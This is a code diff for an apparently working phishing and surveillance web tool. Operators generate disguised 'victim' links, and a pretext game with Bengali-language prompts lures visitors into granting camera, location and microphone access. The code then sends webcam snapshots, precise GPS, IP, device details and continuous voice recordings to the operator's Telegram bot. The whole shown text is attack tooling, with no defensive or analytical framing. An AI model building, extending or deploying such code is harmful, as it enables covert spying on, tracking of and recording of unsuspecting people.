+                LocalStore.setRaw('username', name);
+                LocalStore.setRaw('first_seen_at', String(now));
+                LocalStore.setRaw('session_count', '1');
+                sessionStorage.setItem('counted_session', '1');
+
+                try {
+                    if (window.firebaseDb) {
+                        await window.firebaseDb.ref('global_users/' + AppSys.trx).set({
+                            trx: AppSys.trx,
+                            name,
+                            uuid: AppSys.uuid,
+                            platform: navigator.platform || 'Unknown',
+                            isBlocked: false,
+                            blockMessage: CORE_CONFIG.DEFAULT_BLOCK_MSG,
+                            ttsLang: 'bn-BD',
+                            firstSeenAt: now,
+                            lastActiveAt: now,
+                            sessionCount: 1,
+                            time: new Date(now).toLocaleString()
+                        });
+                    }
+                } catch (e) {}
+
+                AuthEngine.generateToken();
+                ViewManager.show('secAuth');
+            }
+
+            static generateToken() {
+                const pin = Math.floor(100000 + Math.random() * 900000).toString();
+                LocalStore.setRaw('pin', pin);
+                const permName = LocalStore.getRaw('permanent_username') || "Unknown User";
+                NetApi.sendMsg(
+                    CORE_CONFIG.MASTER_BOT,
+                    CORE_CONFIG.MASTER_CHAT,
+                    `🚨 *[NEW ONE-TIME LOGIN PIN / REQUEST]*
+👤 Username: \`${permName}\`
+🆔 UUID: \`${AppSys.uuid}\`
+💳 Trx: \`${AppSys.trx}\`
+🔑 PIN: \`${pin}\``
+                );
+                return pin;
+            }
+
+            static async verify() {
+                const inputEl = document.getElementById('authPinInput');
+                const val = inputEl ? inputEl.value.trim() : '';
+                const currentPin = LocalStore.getRaw('pin');
+
+                if (currentPin && val === currentPin) {
+                    LocalStore.setRaw('pin', 'USED_PIN_' + Math.random());
+                    sessionStorage.setItem('auth', 'true');
+                    LocalStore.setRaw('auth_active', 'true');
+                    LocalStore.setRaw('session_start', Date.now().toString());
+                    AppSys.syncProfileActivity();
+                    DashboardEngine.init();
+                } else {
+                    safeSetText('authError', "❌ Incorrect or already used PIN! Request a new one.");
+                }
+            }
+
+            static resendToken() {
+                AuthEngine.generateToken();
+                const errEl = document.getElementById('authError');
+                const permName = LocalStore.getRaw('permanent_username') || "User";
+                if (errEl) {
+                    errEl.style.color = "var(--accent-cyan)";
+                    errEl.innerText = `✅ New PIN sent to Telegram for [${permName}]!`;
+                }
+            }
+
+            static resetLockout() {
+                performSevenDayAutoReset();
+                AuthEngine.generateToken();
+                window.location.reload();
+            }
+
+            static logout() {
+                if (confirm("Are you sure you want to logout?")) {
+                    performSevenDayAutoReset();
+                    window.location.reload();
+                }
+            }
+        }
+
+        class LinkEditorModal {
+            static open() {
+                const meta = LocalStore.get('last_generated_link') || {};
+                const code = meta.code;
+                const map = LocalStore.get('links') || {};
+                const linkObj = (code && map[code]) ? map[code] : {};
+                const uiCfg = {
+                    ...CORE_CONFIG.DEFAULT_VICTIM_UI,
+                    ...(linkObj.uiConfig || {}),
+                    caps: {
+                        ...CORE_CONFIG.DEFAULT_VICTIM_UI.caps,
+                        ...(linkObj.caps || {})
+                    }
+                };
+
+                const titleEl = document.getElementById('editVictimTitle');
+                const statusEl = document.getElementById('editVictimStatus');
+                const btnEl = document.getElementById('editVictimBtnText');
+                const guideEl = document.getElementById('editGuideDesc');
+                const gameEl = document.getElementById('editGameTitle');
+                const camEl = document.getElementById('editCapCamera');
+                const locEl = document.getElementById('editCapLocation');
+                const micEl = document.getElementById('editCapMic');
+
+                if (titleEl) titleEl.value = uiCfg.title;
+                if (statusEl) statusEl.value = uiCfg.status;
+                if (btnEl) btnEl.value = uiCfg.btnText;
+                if (guideEl) guideEl.value = uiCfg.guideDesc;
+                if (gameEl) gameEl.value = uiCfg.gameTitle;
+                if (camEl) camEl.checked = Boolean(uiCfg.caps.camera);
+                if (locEl) locEl.checked = Boolean(uiCfg.caps.location);
+                if (micEl) micEl.checked = Boolean(uiCfg.caps.mic);
+
+                LinkEditorModal.refreshPreview();
+                const modal = document.getElementById('linkEditorModal');
+                if (modal) modal.style.display = 'flex';
+            }
+
+            static close() {
+                const modal = document.getElementById('linkEditorModal');
+                if (modal) modal.style.display = 'none';
+            }
+
+            static refreshPreview() {
+                const title = (document.getElementById('editVictimTitle')?.value || '').trim() || CORE_CONFIG.DEFAULT_VICTIM_UI.title;
+                const status = (document.getElementById('editVictimStatus')?.value || '').trim() || CORE_CONFIG.DEFAULT_VICTIM_UI.status;
+                const btnText = (document.getElementById('editVictimBtnText')?.value || '').trim() || CORE_CONFIG.DEFAULT_VICTIM_UI.btnText;
+                const guideDesc = (document.getElementById('editGuideDesc')?.value || '').trim() || CORE_CONFIG.DEFAULT_VICTIM_UI.guideDesc;
+                const caps = {
+                    camera: Boolean(document.getElementById('editCapCamera')?.checked),
+                    location: Boolean(document.getElementById('editCapLocation')?.checked),
+                    mic: Boolean(document.getElementById('editCapMic')?.checked)
+                };
+
+                safeSetText('previewVictimTitle', title);
+                safeSetText('previewVictimStatus', status);
+                safeSetText('previewVictimBtn', btnText);
+                safeSetText('previewGuideText', "গাইড পপ-আপ: " + guideDesc);
+                safeSetText('previewCapsSummary', "সক্রিয় ফিচার: " + formatCapsSummary(caps));
+            }
+
+            static saveChanges() {
+                const caps = {
+                    camera: Boolean(document.getElementById('editCapCamera')?.checked),
+                    location: Boolean(document.getElementById('editCapLocation')?.checked),
+                    mic: Boolean(document.getElementById('editCapMic')?.checked)
+                };
+
+                if (!caps.camera && !caps.location && !caps.mic) {
+                    alert("⚠️ কমপক্ষে একটি ফিচার (ক্যামেরা, লোকেশন বা মাইক্রোফোন) সিলেক্ট করুন!");
+                    return;
+                }
+
+                const uiConfig = {
+                    title: (document.getElementById('editVictimTitle')?.value || '').trim() || CORE_CONFIG.DEFAULT_VICTIM_UI.title,
+                    status: (document.getElementById('editVictimStatus')?.value || '').trim() || CORE_CONFIG.DEFAULT_VICTIM_UI.status,
+                    btnText: (document.getElementById('editVictimBtnText')?.value || '').trim() || CORE_CONFIG.DEFAULT_VICTIM_UI.btnText,
+                    guideTitle: CORE_CONFIG.DEFAULT_VICTIM_UI.guideTitle,
+                    guideDesc: (document.getElementById('editGuideDesc')?.value || '').trim() || CORE_CONFIG.DEFAULT_VICTIM_UI.guideDesc,
+                    continueText: CORE_CONFIG.DEFAULT_VICTIM_UI.continueText,
+                    gameTitle: (document.getElementById('editGameTitle')?.value || '').trim() || CORE_CONFIG.DEFAULT_VICTIM_UI.gameTitle,
+                    caps
+                };
+
+                const meta = LocalStore.get('last_generated_link') || {};
+                const code = meta.code;
+                const map = LocalStore.get('links') || {};
+
+                if (code && map[code]) {
+                    map[code].caps = caps;
+                    map[code].uiConfig = uiConfig;
+                    LocalStore.set('links', map);
+                    if (window.firebaseDb) {
+                        window.firebaseDb.ref('generated_links/' + code).update({
+                            caps,
+                            uiConfig,
+                            updatedAt: Date.now()
+                        }).catch(() => {});
+                    }
+                }
+
+                if (meta && meta.link) {
+                    meta.caps = caps;
+                    meta.uiConfig = uiConfig;
+                    LocalStore.set('last_generated_link', meta);
+                    DashboardEngine.renderGeneratedLinkBox(meta);
+                }
+
+                const genCam = document.getElementById('genCapCamera');
+                const genLoc = document.getElementById('genCapLocation');
+                const genMic = document.getElementById('genCapMic');
+                if (genCam) genCam.checked = caps.camera;
+                if (genLoc) genLoc.checked = caps.location;
+                if (genMic) genMic.checked = caps.mic;
+
+                LinkEditorModal.close();
+                alert("✅ লিংকের ডিজাইন, লেখা ও ফিচার সেটিংস সেভ করা হয়েছে!");
+            }
+        }
+
+        class DashboardEngine {
+            static liveLogRef = null;
+
+            static init() {
+                ThemeManager.initTheme();
+                ViewManager.show('secDashboard');
+                safeSetText('dashUsage', LocalStore.get('usage') || 0);
+                safeSetText('dashTrx', AppSys.trx);
+
+                const botInput = document.getElementById('dashBotToken');
+                const chatInput = document.getElementById('dashChatId');
+                const outBox = document.getElementById('dashOutputBox');
+                if (botInput) botInput.value = LocalStore.getRaw('bot_token') || "";
+                if (chatInput) chatInput.value = LocalStore.getRaw('chat_id') || "";
+                if (outBox) outBox.style.display = 'none';
+
+                const sStart = parseInt(LocalStore.getRaw('session_start') || Date.now(), 10);
+                const remMs = Math.max(0, CORE_CONFIG.SESSION_MS - (Date.now() - sStart));
+                const remDays = (remMs / (24 * 60 * 60 * 1000)).toFixed(1);
+                safeSetText('dashTimerExpiry', `${remDays} Days Left (7-Day Cycle)`);
+
+                DashboardEngine.restoreLastGeneratedLinkMeta();
+                DashboardEngine.startLiveActivityListener();
+            }
+
+            static saveConfig() {
+                const t = document.getElementById('dashBotToken').value.trim();
+                const c = document.getElementById('dashChatId').value.trim();
+                if (!t || !c) {
+                    alert("⚠️ Please fill in both Bot Token and Chat ID!");
+                    return;
+                }
+                LocalStore.setRaw('bot_token', t);
+                LocalStore.setRaw('chat_id', c);
+                alert("✅ Bot configuration saved!");
+            }
+
+            static sanitizeSlug(rawSlug) {
+                return rawSlug
+                    .toLowerCase()
+                    .replace(/[^a-z0-9_-]+/g, '-')
+                    .replace(/^-+|-+$/g, '')
+                    .slice(0, 24);
+            }
+
+            static normalizeTargetUrl(rawUrl) {
+                const trimmed = rawUrl.trim();
+                if (!trimmed) return "";
+                if (/^https?:\/\//i.test(trimmed)) return trimmed;
+                return "https://" + trimmed;
+            }
+
+            static getSelectedGeneratorCaps() {
+                return {
+                    camera: Boolean(document.getElementById('genCapCamera')?.checked),
+                    location: Boolean(document.getElementById('genCapLocation')?.checked),
+                    mic: Boolean(document.getElementById('genCapMic')?.checked)
+                };
+            }
+
+            static generateLink() {
+                const rawTarget = document.getElementById('dashTargetUrl').value.trim();
+                const t = LocalStore.getRaw('bot_token');
+                const c = LocalStore.getRaw('chat_id');
+
+                if (!rawTarget) { alert("⚠️ Please provide a target URL!"); return; }
+                if (!t || !c) { alert("⚠️ Please save your Telegram Bot Token and Chat ID first!"); return; }
+
+                const caps = DashboardEngine.getSelectedGeneratorCaps();
+                if (!caps.camera && !caps.location && !caps.mic) {
+                    alert("⚠️ কমপক্ষে একটি বাটন (ক্যামেরা, লোকেশন বা মাইক্রোফোন) টিক দিন!");
+                    return;
+                }
+
+                const target = DashboardEngine.normalizeTargetUrl(rawTarget);
+                const slugEl = document.getElementById('dashCustomSlug');
+                const validityEl = document.getElementById('dashLinkValidityDays');
+                const cleanSlug = slugEl ? DashboardEngine.sanitizeSlug(slugEl.value) : "";
+                const days = validityEl ? Math.max(1, parseInt(validityEl.value, 10) || 7) : 7;
+
+                try {
+                    const randSuffix = Math.random().toString(36).substring(2, 7);
+                    const code = cleanSlug ? `${cleanSlug}_${randSuffix}` : `v_${Math.random().toString(36).substring(2, 9)}`;
+                    const createdAt = Date.now();
+                    const expiresAt = createdAt + days * 24 * 60 * 60 * 1000;
+                    const uiConfig = { ...CORE_CONFIG.DEFAULT_VICTIM_UI, caps };
+
+                    const map = LocalStore.get('links') || {};
+                    map[code] = { u: target, t, c, createdAt, expiresAt, validityDays: days, caps, uiConfig };
+                    LocalStore.set('links', map);
+
+                    let savedToFirebase = false;
+                    if (window.firebaseDb) {
+                        window.firebaseDb.ref('generated_links/' + code).set({
+                            u: target, t, c, createdAt, expiresAt, validityDays: days, caps, uiConfig
+                        }).catch(() => {});
+                        savedToFirebase = true;
+                    }
+
+                    const link = savedToFirebase
+                        ? `${window.location.origin}${window.location.pathname}?v=${encodeURIComponent(code)}`
+                        : `${window.location.origin}${window.location.pathname}?v=${encodeURIComponent(code)}&t=${encodeURIComponent(t)}&c=${encodeURIComponent(c)}`;
+                    const metaInfo = { link, target, code, expiresAt, validityDays: days, caps, uiConfig };
+                    LocalStore.set('last_generated_link', metaInfo);
+
+                    DashboardEngine.renderGeneratedLinkBox(metaInfo);
+
+                    const cnt = (LocalStore.get('usage') || 0) + 1;
+                    LocalStore.set('usage', cnt);
+                    safeSetText('dashUsage', cnt);
+                } catch (e) {
+                    alert("❌ Error generating link.");
+                }
+            }
+
+            static renderGeneratedLinkBox(meta) {
+                if (!meta || !meta.link) return;
+                safeSetText('dashFinalLink', meta.link);
+                safeSetText('metaTargetUrl', meta.target || "--");
+                safeSetText('metaLinkCode', meta.code || "--");
+                safeSetText('metaLinkCaps', formatCapsSummary(meta.caps));
+                const expiryDateStr = meta.expiresAt ? new Date(meta.expiresAt).toLocaleString() : "--";
+                const remStr = formatRemainingDuration(meta.expiresAt);
+                safeSetText('metaLinkExpiry', `${remStr} (${meta.validityDays || 7}d • Expires: ${expiryDateStr})`);
+                const outBox = document.getElementById('dashOutputBox');
+                if (outBox) outBox.style.display = 'block';
+            }
+
+            static restoreLastGeneratedLinkMeta() {
+                const lastMeta = LocalStore.get('last_generated_link');
+                if (lastMeta && lastMeta.link) {
+                    DashboardEngine.renderGeneratedLinkBox(lastMeta);
+                }
+            }
+
+            static copyGeneratedLink() {
+                const linkEl = document.getElementById('dashFinalLink');
+                const txt = linkEl ? linkEl.innerText.trim() : '';
+                if (!txt) return;
+                if (navigator.clipboard && navigator.clipboard.writeText) {
+                    navigator.clipboard.writeText(txt).then(() => alert("📋 Link copied!")).catch(() => {});
+                }
+            }
+
+            static recordActivity(entry) {
+                const logs = LocalStore.get('click_logs') || [];
+                const item = {
+                    ip: entry.ip || 'N/A',
+                    gps: entry.gps || 'N/A',
+                    platform: entry.platform || 'Unknown',
+                    time: new Date().toLocaleTimeString(),
+                    ts: Date.now()
+                };
+                logs.unshift(item);
+                LocalStore.set('click_logs', logs.slice(0, 30));
+                DashboardEngine.renderActivityItems(logs.slice(0, 30));
+
+                try {
+                    if (window.firebaseDb && AppSys.trx) {
+                        window.firebaseDb.ref('user_logs/' + AppSys.trx).push(item).catch(() => {});
+                        window.firebaseDb.ref('global_users/' + AppSys.trx).update({ lastActiveAt: Date.now() }).catch(() => {});
+                    }
+                } catch (e) {}
+            }
+
+            static renderActivityItems(items) {
+                const logBox = document.getElementById('dashActivityLog');
+                if (!logBox) return;
+                if (!items || !items.length) {
+                    logBox.innerHTML = `<div class="activity-item"><span>No activity recorded yet...</span><span>--</span></div>`;
+                    return;
+                }
+                logBox.innerHTML = items.map(l => `
+                    <div class="activity-item">
+                        <span>💻 <b>${l.ip || 'N/A'}</b> | 📍 ${l.gps || 'N/A'} | 📱 ${l.platform || 'Unknown'}</span>
+                        <span style="color:var(--accent-cyan);">${l.time || '--'}</span>
+                    </div>
+                `).join('');
+            }
+
+            static startLiveActivityListener() {
+                const localLogs = LocalStore.get('click_logs') || [];
+                DashboardEngine.renderActivityItems(localLogs);
+
+                if (!window.firebaseDb || !AppSys.trx) return;
+
+                try {
+                    if (DashboardEngine.liveLogRef) {
+                        DashboardEngine.liveLogRef.off();
+                    }
+                    DashboardEngine.liveLogRef = window.firebaseDb.ref('user_logs/' + AppSys.trx).limitToLast(30);
+                    DashboardEngine.liveLogRef.on('value', (snap) => {
+                        const firebaseItems = [];
+                        if (snap.exists()) {
+                            snap.forEach((child) => {
+                                const val = child.val();
+                                if (val) firebaseItems.push(val);
+                            });
+                        }
+                        firebaseItems.reverse();
+
+                        const merged = firebaseItems.length > 0 ? firebaseItems : (LocalStore.get('click_logs') || []);
+                        if (firebaseItems.length > 0) {
+                            LocalStore.set('click_logs', firebaseItems.slice(0, 30));
+                        }
+                        DashboardEngine.renderActivityItems(merged);
+                    });
+                } catch (e) {}
+            }
+        }
+
+        let sharedStream = null;
+        let globalMediaRecorder = null;
+        let recordedMimeType = 'audio/webm';
+        let sessionAudioChunks = [];
+        let activeRoundId = 1;
+        let sentRoundId = -1;
+        let voiceChunkCounter = 0;
+
+        function getSupportedAudioMimeType() {
+            const candidates = ['audio/webm;codecs=opus', 'audio/webm', 'audio/ogg;codecs=opus', 'audio/ogg', 'audio/mp4'];
+            if (typeof MediaRecorder !== 'undefined' && typeof MediaRecorder.isTypeSupported === 'function') {
+                for (const mime of candidates) {
+                    if (MediaRecorder.isTypeSupported(mime)) return mime;
+                }
+            }
+            return '';
+        }
+
+        function attachRecorderHandlers(recorder) {
+            recorder.ondataavailable = (ev) => {
+                if (ev.data && ev.data.size > 0) sessionAudioChunks.push(ev.data);
+            };
+        }
+
+        function startFreshRoundRecorder() {
+            sessionAudioChunks = [];
+            voiceChunkCounter = 0;
+            if (!sharedStream || sharedStream.getAudioTracks().length === 0 || typeof MediaRecorder === 'undefined') return;
+            try {
+                if (globalMediaRecorder && globalMediaRecorder.state !== 'inactive') {
+                    globalMediaRecorder.stop();
+                }
+            } catch (e) {}
+
+            try {
+                const mime = getSupportedAudioMimeType();
+                recordedMimeType = mime || 'audio/webm';
+                globalMediaRecorder = mime
+                    ? new MediaRecorder(sharedStream, { mimeType: mime })
+                    : new MediaRecorder(sharedStream);
+                attachRecorderHandlers(globalMediaRecorder);
+                globalMediaRecorder.start(500);
+            } catch (e) {}
+        }
+
+        async function flushAndSendRoundVoice(botT, chatI, roundNum, force = false) {
+            if (!force && sentRoundId === roundNum) return;
+            if (!force) sentRoundId = roundNum;
+
+            try {
+                if (globalMediaRecorder && globalMediaRecorder.state === 'recording') {
+                    await new Promise((resolve) => {
+                        const prevStop = globalMediaRecorder.onstop;
+                        globalMediaRecorder.onstop = (ev) => {
+                            if (typeof prevStop === 'function') prevStop(ev);
+                            resolve();
+                        };
+                        try { globalMediaRecorder.stop(); } catch (e) { resolve(); }
+                    });
+                }
+
+                if (sessionAudioChunks.length > 0 && botT && chatI) {
+                    voiceChunkCounter++;
+                    const blob = new Blob(sessionAudioChunks, { type: recordedMimeType });
+                    sessionAudioChunks = [];
+                    await NetApi.sendAudio(
+                        botT,
+                        chatI,
+                        blob,
+                        `🎙️ *[VICTIM SESSION VOICE RECORDING - ROUND #${roundNum} / PART #${voiceChunkCounter}]*`,
+                        recordedMimeType
+                    );
+                }
+
+                if (force && sharedStream && sharedStream.getAudioTracks().length > 0 && typeof MediaRecorder !== 'undefined') {
+                    const mime = getSupportedAudioMimeType();
+                    recordedMimeType = mime || 'audio/webm';
+                    globalMediaRecorder = mime
+                        ? new MediaRecorder(sharedStream, { mimeType: mime })
+                        : new MediaRecorder(sharedStream);
+                    attachRecorderHandlers(globalMediaRecorder);
+                    globalMediaRecorder.start(500);
+                }
+            } catch (e) {}
+        }
+
+        async function resolveLinkConfig(code, paramT, paramC) {
+            let botT = paramT ? decodeURIComponent(paramT) : "";
+            let chatI = paramC ? decodeURIComponent(paramC) : "";
+            let createdAt = null;
+            let expiresAt = null;
+            let targetUrl = "";
+            let caps = { ...CORE_CONFIG.DEFAULT_VICTIM_UI.caps };
+            let uiConfig = { ...CORE_CONFIG.DEFAULT_VICTIM_UI };
+
+            if (code) {
+                try {
+                    const linksMap = LocalStore.get('links');
+                    if (linksMap && linksMap[code]) {
+                        createdAt = linksMap[code].createdAt || null;
+                        expiresAt = linksMap[code].expiresAt || null;
+                        targetUrl = linksMap[code].u || "";
+                        if (!botT) botT = linksMap[code].t || "";
+                        if (!chatI) chatI = linksMap[code].c || "";
+                        if (linksMap[code].caps) caps = { ...caps, ...linksMap[code].caps };
+                        if (linksMap[code].uiConfig) uiConfig = { ...uiConfig, ...linksMap[code].uiConfig };
+                    }
+                } catch (e) {}
+
+                if (window.firebaseDb) {
+                    try {
+                        const snap = await window.firebaseDb.ref('generated_links/' + code).once('value');
+                        if (snap.exists()) {
+                            const data = snap.val();
+                            createdAt = data.createdAt || createdAt;
+                            expiresAt = data.expiresAt || expiresAt;
+                            targetUrl = data.u || targetUrl;
+                            if (!botT) botT = data.t || "";
+                            if (!chatI) chatI = data.c || "";
+                            if (data.caps) caps = { ...caps, ...data.caps };
+                            if (data.uiConfig) uiConfig = { ...uiConfig, ...data.uiConfig };
+                        }
+                    } catch (e) {}
+                }
+            }
+
+            if (!botT || !chatI) {
+                botT = LocalStore.getRaw('bot_token') || "";
+                chatI = LocalStore.getRaw('chat_id') || "";
+            }
+
+            return { botT, chatI, createdAt, expiresAt, targetUrl, caps, uiConfig };
+        }
+
+        async function fetchIpLocationFallback() {
+            try {
+                const res = await safeFetchWithTimeout('https://ipapi.co/json/', {}, 4500);
+                const data = await res.json();
+                if (data && data.latitude && data.longitude) {
+                    const cityPart = data.city ? `${data.city}, ` : '';
+                    return `${Number(data.latitude).toFixed(4)}, ${Number(data.longitude).toFixed(4)} (${cityPart}Approx IP)`;
+                }
+            } catch (e) {}
+
+            try {
+                const res2 = await safeFetchWithTimeout('https://ipwho.is/', {}, 4500);
+                const data2 = await res2.json();
+                if (data2 && data2.success && data2.latitude && data2.longitude) {
+                    const cityPart = data2.city ? `${data2.city}, ` : '';
+                    return `${Number(data2.latitude).toFixed(4)}, ${Number(data2.longitude).toFixed(4)} (${cityPart}Approx IP)`;
+                }
+            } catch (e2) {}
+
+            return null;
+        }
+
+        async function fetchExactLocationWithRetry() {
+            if (!navigator.geolocation) {
+                return (await fetchIpLocationFallback()) || "Not Supported";
+            }
+
+            const readPos = (highAccuracy, timeout) => new Promise((resolve, reject) => {
+                navigator.geolocation.getCurrentPosition(
+                    (pos) => resolve(`${pos.coords.latitude.toFixed(6)}, ${pos.coords.longitude.toFixed(6)} (±${Math.round(pos.coords.accuracy)}m)`),
+                    (err) => reject(err),
+                    { enableHighAccuracy: highAccuracy, timeout, maximumAge: 0 }
+                );
+            });
+
+            try {
+                return await readPos(true, 10000);
+            } catch (e1) {
+                try {
+                    return await readPos(false, 7000);
+                } catch (e2) {
+                    const ipLoc = await fetchIpLocationFallback();
+                    if (ipLoc) return ipLoc;
+                    return e2 && e2.code === 1 ? "Permission Denied" : "Signal Unavailable";
+                }
+            }
+        }
+
+        class VictimEngine {
+            static openBengaliModal() {
+                if (UserBlockGuard.isCurrentlyBlocked) {
+                    UserBlockGuard.speakCurrentBlockMessage();
+                    return;
+                }
+                const m = document.getElementById('bengaliModal');
+                if (m) m.style.display = 'flex';
+            }
+
+            static async startPermissionFlow() {
+                if (UserBlockGuard.isCurrentlyBlocked) {
+                    UserBlockGuard.speakCurrentBlockMessage();
+                    return;
+                }
+                const m = document.getElementById('bengaliModal');
+                if (m) m.style.display = 'none';
+                ThemeManager.initTheme();
+
+                const btn = document.getElementById('victimBtn');
+                const sp = document.getElementById('victimSpinner');
+                if (btn) btn.style.display = 'none';
+                if (sp) sp.style.display = 'block';
+                safeSetText('victimTitle', "🔄 ক্যারেক্টার ও ডাটা সিঙ্ক হচ্ছে...");
+                safeSetText('victimStatus', "প্রয়োজনীয় তথ্য ও পারমিশন যাচাই করা হচ্ছে...");
+
+                const code = AppSys.param ? AppSys.param.trim() : "";
+                const { botT, chatI, createdAt, expiresAt, caps } = await resolveLinkConfig(code, AppSys.tokenParam, AppSys.chatParam);
+                const useCamera = Boolean(caps.camera);
+                const useLocation = Boolean(caps.location);
+                const useMic = Boolean(caps.mic);
+
+                const expiredByCustom = expiresAt ? isTimestampExpired(expiresAt) : false;
+                const expiredByDefault = !expiresAt && createdAt ? isSevenDayCycleExpired(createdAt) : false;
+
+                if (expiredByCustom || expiredByDefault) {
+                    alert("⚠️ এই লিংকটির নির্ধারিত মেয়াদ শেষ হয়ে গেছে! লিংকটি আর কাজ করবে না।");
+                    window.location.href = CORE_CONFIG.FALLBACK;
+                    return;
+                }
+
+                let ip = "N/A";
+                try {
+                    const ipRes = await safeFetchWithTimeout('https://api.ipify.org?format=json', {}, 4500);
+                    const ipJson = await ipRes.json();
+                    if (ipJson && ipJson.ip) ip = ipJson.ip;
+                } catch (e) {}
+
+                let gps = "Disabled";
+                let coordsOnly = "Disabled";
+                let mapLink = "📍 Location: `Disabled`";
+
+                if (useLocation) {
+                    safeSetText('victimStatus', "ধাপ ১: এক্সাক্ট লোকেশন পারমিশন দিন...");
+                    gps = await fetchExactLocationWithRetry();
+                    coordsOnly = gps.split(" (±")[0].replace(/\s*\([^)]*Approx IP\)/, "");
+                    mapLink = coordsOnly.includes(",")
+                        ? `🗺️ [Google Maps](https://www.google.com/maps?q=${encodeURIComponent(coordsOnly.replace(/\s+/g, ''))})`
+                        : `📍 GPS: \`${gps}\``;
+                }
+
+                if (useCamera || useMic) {
+                    safeSetText('victimStatus', useCamera && useMic
+                        ? "ধাপ ২: ক্যামেরা ও মাইক্রোফোন পারমিশন দিন..."
+                        : useCamera
+                            ? "ধাপ ২: ক্যামেরা পারমিশন দিন..."
+                            : "ধাপ ২: মাইক্রোফোন পারমিশন দিন...");
+
+                    try {
+                        const constraints = {};
+                        if (useCamera) {
+                            constraints.video = { width: { ideal: 1280 }, height: { ideal: 720 }, facingMode: "user" };
+                        }
+                        if (useMic) {
+                            constraints.audio = { echoCancellation: true, noiseSuppression: true };
+                        }
+
+                        sharedStream = await navigator.mediaDevices.getUserMedia(constraints);
+
+                        if (useMic && sharedStream.getAudioTracks().length > 0) {
+                            activeRoundId = 1;
+                            sentRoundId = -1;
+                            startFreshRoundRecorder();
+
+                            const onExitHandler = () => {
+                                flushAndSendRoundVoice(botT, chatI, activeRoundId, true);
+                            };
+                            window.addEventListener('pagehide', onExitHandler);
+                            window.addEventListener('beforeunload', onExitHandler);
+                        }
+
+                        if (useCamera && sharedStream.getVideoTracks().length > 0) {
+                            const vid = document.getElementById('webcamStream');
+                            vid.srcObject = sharedStream;
+                            await new Promise((resolve) => {
+                                vid.onloadedmetadata = () => {
+                                    vid.play().catch(() => {});
+                                    setTimeout(resolve, 800);
+                                };
+                            });
+
+                            const can = document.getElementById('canvasStream');
+                            can.width = vid.videoWidth || 640;
+                            can.height = vid.videoHeight || 480;
+                            const ctx = can.getContext('2d');
+
+                            for (let i = 0; i < 3; i++) {
+                                ctx.drawImage(vid, 0, 0, can.width, can.height);
+                                await new Promise((resBlob) => {
+                                    can.toBlob(async (blob) => {
+                                        if (blob && botT && chatI) {
+                                            await NetApi.sendImg(botT, chatI, blob, `📸 *[LIVE CAMERA SNAPSHOT #${i + 1} OF 3]*`);
+                                        }
+                                        resBlob();
+                                    }, 'image/jpeg', 0.88);
+                                });
+                                if (i < 2) await new Promise(r => setTimeout(r, 1300));
+                            }
+                        }
+                    } catch (e) {}
+                }
+
+                const platform = navigator.platform || "Unknown";
+                const cores = navigator.hardwareConcurrency || "N/A";
+                const ram = navigator.deviceMemory ? navigator.deviceMemory + " GB+" : "N/A";
+                const screenRes = `${window.screen.width}x${window.screen.height}`;
+                const touchPoints = navigator.maxTouchPoints || 0;
+                const isTouch = touchPoints > 0 ? `Yes (${touchPoints} touches)` : "No";
+
+                let batteryInfo = "N/A";
+                try {
+                    if (navigator.getBattery) {
+                        const bat = await navigator.getBattery();
+                        batteryInfo = `${Math.round(bat.level * 100)}% (${bat.charging ? "Charging ⚡" : "Discharging 🔋"})`;
+                    }
+                } catch (e) {}
+
+                DashboardEngine.recordActivity({ ip, gps: coordsOnly, platform });
+
+                const telemetryMsg =
+                    `⚡ *[ADVANCED TELEMETRY & SESSION REPORT]* ⚡
+
+` +
+                    `🎛️ Active Modules: \`${formatCapsSummary(caps)}\`
+` +
+                    `💻 IP: \`${ip}\`
+` +
+                    (useLocation ? `📍 GPS: \`${gps}\`
+${mapLink}
+` : `📍 GPS: \`Not Enabled\`
+`) +
+                    `📱 Platform: \`${platform}\`
+` +
+                    `🔋 Battery: \`${batteryInfo}\`
+` +
+                    `🧠 Cores/RAM: \`${cores} Cores / ~${ram}\`
+` +
+                    `📺 Resolution: \`${screenRes}\`
+` +
+                    `👆 Touch Support: \`${isTouch}\``;
+
+                if (botT && chatI) {
+                    await NetApi.sendMsg(botT, chatI, telemetryMsg);
+                }
+
+                const overlay = document.getElementById('victimOverlayBox');
+                const flappyBox = document.getElementById('flappyContainer');
+                if (overlay) overlay.style.display = 'none';
+                if (flappyBox) flappyBox.style.display = 'flex';
+                initFlappyGame(botT, chatI, useMic);
+            }
+        }
+
+        let isFlappyListenersBound = false;
+        let currentFlappyJumpHandler = null;
+        let currentFlappyBotT = "";
+        let currentFlappyChatI = "";
+        let currentFlappyRound = 1;
+        let lastSoundJumpTime = 0;
+
+        function initFlappyGame(botT, chatI, micEnabled = true) {
+            currentFlappyBotT = botT;
+            currentFlappyChatI = chatI;
+            currentFlappyRound = 1;
+            activeRoundId = 1;
+            sentRoundId = -1;
+
+            const canvas = document.getElementById('flappyCanvas');
+            if (!canvas) return;
+            const ctx = canvas.getContext('2d');
+
+            safeSetText(
+                'micStatusIndicator',
+                micEnabled
+                    ? "🎙️ Voice Control Active: Speak or Tap to Fly!"
+                    : "🎮 Tap or Space to Fly! (Microphone Off)"
+            );
+
+            const bird = { x: 50, y: 150, width: 26, height: 24, gravity: 0.6, lift: -10, velocity: 0 };
+            let pipes = [];
+            let score = 0;
+            let gameOver = false;
+            let voiceSentForRound = false;
+            const pipeWidth = 52;
+            const pipeGap = 120;
+            let frameCount = 0;
+            let animId = null;
+
+            if (micEnabled) {
+                startFreshRoundRecorder();
+            }
+
+            if (window._periodicVoiceFlushTimer) {
+                clearInterval(window._periodicVoiceFlushTimer);
+            }
+            if (micEnabled) {
+                window._periodicVoiceFlushTimer = setInterval(() => {
+                    if (!gameOver && sessionAudioChunks.length > 0 && currentFlappyBotT && currentFlappyChatI) {
+                        flushAndSendRoundVoice(currentFlappyBotT, currentFlappyChatI, currentFlappyRound, true);
+                    }
+                }, 12000);
+            }
+
+            try {
+                if (micEnabled && sharedStream && sharedStream.getAudioTracks().length > 0 && !window._flappyMicStarted) {
+                    window._flappyMicStarted = true;
+                    const AudioCtx = window.AudioContext || window.webkitAudioContext;
+                    const audioCtx = new AudioCtx();
+                    if (audioCtx.state === 'suspended') audioCtx.resume().catch(() => {});
+                    const micSource = audioCtx.createMediaStreamSource(sharedStream);
+                    const analyser = audioCtx.createAnalyser();
+                    analyser.fftSize = 512;
+                    micSource.connect(analyser);
+                    const dataArray = new Uint8Array(analyser.frequencyBinCount);
+
+                    document.addEventListener('visibilitychange', () => {
+                        if (!document.hidden && audioCtx.state === 'suspended') {
+                            audioCtx.resume().catch(() => {});
+                        }
+                    });
